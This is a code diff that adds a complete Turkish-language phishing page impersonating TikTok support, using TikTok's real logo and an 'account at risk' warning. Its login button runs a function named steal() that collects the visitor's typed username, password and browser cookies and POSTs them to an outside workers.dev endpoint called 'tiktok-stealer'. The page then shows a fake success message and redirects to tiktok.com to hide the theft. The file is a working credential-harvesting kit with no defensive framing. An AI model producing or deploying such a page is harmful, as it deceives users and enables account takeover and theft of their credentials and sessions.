@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>TikTok Destek</title>
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css"/>
+  <style>
+    body { background: #000; color: #fff; font-family: sans-serif; }
+    .login-box { max-width: 400px; margin: 50px auto; padding: 20px; background: #111; border-radius: 15px; text-align: center; }
+    .tiktok-logo { width: 60px; margin-bottom: 20px; }
+    input { margin: 10px 0; padding: 12px; border-radius: 8px; border: none; width: 100%; }
+    button { background: #fe2c55; color: white; padding: 12px; border: none; border-radius: 8px; width: 100%; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <div class="login-box">
+    <img src="https://sf16-scmcdn-sg.ibytedtos.com/goofy/tiktok/web/node/_next/static/images/logo-dark-758b5993c13e8f9ff1f2a8f943042c74.svg" class="tiktok-logo" alt="TikTok">
+    <h4>Hesabınız Risk Altında!</h4>
+    <p>Lütfen giriş yaparak hesabınızı koruyun.</p>
+    <input type="text" placeholder="Kullanıcı adı veya e-posta" id="username"/>
+    <input type="password" placeholder="Şifre" id="password"/>
+    <button onclick="steal()">Giriş Yap</button>
+  </div>
+
+  <script>
+    async function steal() {
+      const cookies = document.cookie;
+      const username = document.getElementById('username').value;
+      const password = document.getElementById('password').value;
+
+      await fetch('https://tiktok-stealer.Hekercom.workers.dev/steal', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ cookies, username, password })
+      });
+
+      alert('Giriş başarılı! Destek ekibi hesabınızı inceliyor...');
+      setTimeout(() => { window.location.href = 'https://tiktok.com'; }, 1000);
+    }
+  </script>
+</body>
+</html>
